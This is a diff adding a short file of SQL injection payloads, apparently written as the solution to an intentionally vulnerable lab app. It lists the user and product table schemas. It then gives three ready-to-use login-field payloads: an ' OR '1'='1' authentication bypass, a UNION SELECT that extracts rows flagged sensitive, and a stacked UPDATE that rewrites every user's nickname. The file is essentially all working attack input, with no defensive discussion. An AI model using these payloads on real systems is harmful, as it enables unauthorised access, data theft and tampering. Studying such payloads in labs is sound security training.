@@ -1,0 +1,31 @@
+# SQL Injection Payloads - Correct Column Counts
+
+# ============================================
+# DATABASE SCHEMA:
+# ============================================
+# auth_user: 11 columns
+#   id, password, last_login, is_superuser, username, last_name, email, 
+#   is_staff, is_active, date_joined, first_name
+
+# sqli_vuln_product: 5 columns
+#   id, name, price, description, is_sensitive
+
+# ============================================
+# OPTION 1: Authentication Bypass Only
+# ============================================
+Username: ' OR '1'='1' --
+Password: anything
+
+# ============================================
+# OPTION 2: Bypass + Data Extraction
+# ============================================
+Username: ' OR '1'='1' UNION SELECT id, name, price, description, is_sensitive, 1, 1, 1, 1, 1, 1 FROM sqli_vuln_product WHERE is_sensitive=1; --
+Password: anything
+
+# ============================================
+# OPTION 3: All Three Actions
+# ============================================
+# SQLite may not support multiple statements in execute(), so we use two approaches:
+
+Username: ' OR '1'='1'; UPDATE core_userprofile SET nickname='Sami_53123' WHERE 1=1; --
+Password: anything
